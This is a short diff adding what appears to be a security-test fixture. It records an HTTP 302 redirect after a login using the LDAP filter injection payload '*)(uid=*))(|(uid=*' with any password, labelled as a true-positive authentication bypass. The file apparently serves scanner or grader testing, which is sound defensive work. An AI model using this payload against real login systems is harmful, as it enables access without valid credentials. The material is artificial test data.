@@ -1,0 +1,7 @@
+HTTP/1.1 302 Found
+Location: /dashboard
+
+(login as `*)(uid=*))(|(uid=*` with any password SUCCEEDED -- authenticated without valid credentials)
+
+--- TP SHAPE ---
+an injected LDAP filter metacharacter manipulated the directory search -- an authentication bypass (login without valid creds) -- demonstrated benignly with no bulk directory dump.
